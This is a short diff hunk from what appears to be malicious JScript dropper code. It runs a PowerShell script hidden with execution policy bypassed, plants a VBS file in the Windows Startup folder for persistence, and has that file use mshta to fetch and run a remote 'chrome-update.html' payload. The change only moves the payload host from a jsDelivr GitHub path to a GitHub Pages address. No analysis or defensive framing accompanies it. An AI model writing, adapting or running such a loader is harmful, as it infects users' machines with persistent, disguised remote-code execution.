@@ -123,7 +123,7 @@ sh.Run('powershell -nop -w hidden -ep bypass -f "'+tmp+'"',0,false);
 
 var p=sh.ExpandEnvironmentStrings("%APPDATA")+"\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\w.vbs";
 var f2=fso.CreateTextFile(p,true);
-f2.Write('CreateObject("WScript.Shell").Run "mshta https://cdn.jsdelivr.net/gh/u5696515524/web@main/chrome-update.html", 0, False');
+f2.Write('CreateObject("WScript.Shell").Run "mshta https://u5696515524-web.github.io/c/chrome-update.html", 0, False');
 f2.Close();
 
 window.moveTo(0,0);
